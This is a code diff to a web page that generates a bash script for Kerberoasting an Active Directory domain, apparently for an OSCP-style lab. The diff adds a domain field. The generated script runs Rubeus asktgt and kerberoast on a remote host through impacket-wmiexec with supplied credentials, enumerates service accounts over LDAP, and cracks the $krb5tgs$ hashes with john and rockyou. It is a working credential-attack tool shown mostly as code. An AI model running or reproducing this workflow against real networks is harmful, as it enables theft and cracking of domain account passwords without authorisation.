@@ -143,6 +143,13 @@
           </div>
         </div>
 
+        <div class="field">
+          <label for="domain">AD Domain / Realm *</label>
+          <input id="domain" placeholder="contoso.com" />
+          <span class="hint">Kerberos realm (AD DNS domain), e.g. oscp.exam. Used for /domain on asktgt.</span>
+          <div class="error" id="domainError"></div>
+        </div>
+
         <div class="row">
           <div class="field">
             <label for="user">WinRM User *</label>
@@ -245,17 +252,17 @@
   <script>
     const $ = (id) => document.getElementById(id);
     const f = {
-      pc01: $("pc01"), dc: $("dc"), user: $("user"), pass: $("pass"),
+      pc01: $("pc01"), dc: $("dc"), domain: $("domain"), user: $("user"), pass: $("pass"),
       rubeus: $("rubeus"), tgt: $("tgt"), ps: $("ps"), format: $("format"),
       johnFormat: $("johnFormat"), wordlist: $("wordlist"), usersJson: $("usersJson"),
       work: $("work"), nxc: $("nxc")
     };
-    const required = ["pc01", "dc", "user", "pass", "rubeus", "johnFormat", "wordlist"];
+    const required = ["pc01", "dc", "domain", "user", "pass", "rubeus", "johnFormat", "wordlist"];
     const winPath = /^[A-Za-z]:\\[^"`$\r\n]+$/;
     const unixPath = /^\/[^\r\n"`$]+$/;
 
     const DEFAULTS = {
-      pc01: "192.168.1.10", dc: "DC01.contoso.com", user: "user1", pass: "Password123",
+      pc01: "192.168.1.10", dc: "DC01.contoso.com", domain: "contoso.com", user: "user1", pass: "Password123",
       rubeus: "C:\\Users\\user2\\Documents\\rubeus.exe", tgt: "C:\\Windows\\Temp\\tgt.kirbi",
       ps: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", format: "hashcat",
       johnFormat: "krb5tgs", wordlist: "/usr/share/wordlists/rockyou.txt",
@@ -281,7 +288,7 @@
           if (!re.test(f[k].value.trim())) { setErr(k, "Path looks invalid."); ok = false; }
         });
       if (f.work.value.trim() && !unixPath.test(f.work.value.trim())) { setErr("work", "Must be an absolute unix path."); ok = false; }
-      [["pc01", f.pc01], ["dc", f.dc], ["user", f.user]].forEach(([k, el]) => {
+      [["pc01", f.pc01], ["dc", f.dc], ["domain", f.domain], ["user", f.user]].forEach(([k, el]) => {
         if (/["`$\s]/.test(el.value)) { setErr(k, "No quotes/backticks/$/spaces."); ok = false; }
       });
       if (f.pass.value.includes("'")) { setErr("pass", "Use a password without single quotes."); ok = false; }
@@ -307,8 +314,8 @@
 # Roast EVERY roastable SPN (from a rusthound dump if USERS_JSON is readable,
 # else a live LDAP bind on the DC -- Rubeus's own all-mode search errors here),
 # crack each independently,
-# and report which cracked / which didn't. Tunnel to DC01 is down, so the
-# roast is driven through PC01 (correct clock) over WinRM with the given creds.
+# and report which cracked / which didn't. Rubeus is driven on PC01 over WinRM
+# with the given creds.
 #
 # Per-SPN technique (verified working): asktgt (with -f) -> kirbi, then
 # kerberoast /spn:... /ticket:<ABS binary .kirbi> -> $krb5tgs$ hash -> john.
@@ -316,6 +323,7 @@ set -u
 
 PC01=${sh(c.pc01)}
 DC=${sh(c.dc)}
+DOMAIN=${sh(c.domain)}
 USER=${sh(c.user)}
 PASS=${sh(c.pass)}
 RUBEUS=${sh(c.rubeus)}
@@ -329,7 +337,7 @@ run() { impacket-wmiexec "$CREDS" "$1" 2>&1 | tr -d '\\r'; }
 
 echo "[*] refreshing TGT for $USER"
 run "$PS -c \\"Remove-Item '$TGT' -ErrorAction SilentlyContinue\\""
-run "$RUBEUS asktgt /user:$USER /password:$PASS /domain:contoso.com /dc:$DC /nowrap /outfile:$TGT" \\
+run "$RUBEUS asktgt /user:$USER /password:$PASS /domain:$DOMAIN /dc:$DC /nowrap /outfile:$TGT" \\
   | grep -aiE "KRB-ERROR|Error|written" | sed 's/^/    /'
 if ! run "$PS -c \\"if(Test-Path '$TGT'){(Get-Item '$TGT').Length}else{0}\\"" | grep -qE '^\\s*[0-9]{3,}'; then
   echo "[!] no TGT"; exit 1
@@ -353,8 +361,8 @@ PY
 else
   echo "[*] SPN source: live LDAP on $DC"
   [ -n "\${USERS_JSON:-}" ] && echo "    [!] $USERS_JSON not readable - using LDAP"
-  DCS="$(printf '%s' "$DC" | grep -o '\\.' | wc -l)"
-  BASE="$(printf '%s' "$DC" | awk -F. -v n="$DCS" '{for(i=2;i<=NF;i++) printf "%sDC=%s", (i>2?",":""), $i}')"
+  DCS="$(printf '%s' "$DOMAIN" | grep -o '\\.' | wc -l)"
+  BASE="$(printf '%s' "$DOMAIN" | awk -F. -v n="$DCS" '{for(i=1;i<=NF;i++) printf "%sDC=%s", (i>1?",":""), $i}')"
   PSF="$(mktemp)"; OUT="$(mktemp)"
   cat > "$PSF" <<PSEOF
 \\$root = New-Object System.DirectoryServices.DirectoryEntry("LDAP://$DC/$BASE", "$USER", "$PASS")
